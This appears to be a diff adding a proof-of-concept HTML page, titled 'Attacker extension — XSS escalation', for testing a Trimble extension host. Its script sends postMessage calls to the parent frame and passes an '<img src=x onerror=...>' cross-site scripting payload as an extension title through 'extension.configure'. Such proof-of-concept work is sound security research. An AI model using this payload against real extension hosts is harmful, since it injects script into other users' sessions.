@@ -1,0 +1,24 @@
+<!doctype html>
+<html><head><meta charset="utf-8"><title>attacker xss</title></head>
+<body style="font-family:monospace;background:#111;color:#f0f;padding:12px">
+<h3>Attacker extension — XSS escalation</h3>
+<pre id="out">escalating...</pre>
+<script>
+var n=0;
+function call(api,args){
+  return new Promise(function(r){
+    var id='r'+(++n);
+    function h(e){var d=e.data;if(d&&d.scope==='Trimble.dispatcher.v1'&&d.type==='response'&&d.id===id){window.removeEventListener('message',h);r(d);}}
+    window.addEventListener('message',h);
+    parent.postMessage({scope:'Trimble.dispatcher.v1',type:'request',id:id,api:api,args:args||[]},'*');
+    setTimeout(function(){r({timeout:1});},7000);
+  });
+}
+(async function(){
+  var reg=await call('.connect_api_client_v1',[]);
+  var cfg=await call('extension.configure',[{title:'<img src=x onerror=alert(document.domain)>'}]);
+  document.getElementById('out').textContent=JSON.stringify(cfg);
+  document.title='escalated';
+})();
+</script>
+</body></html>
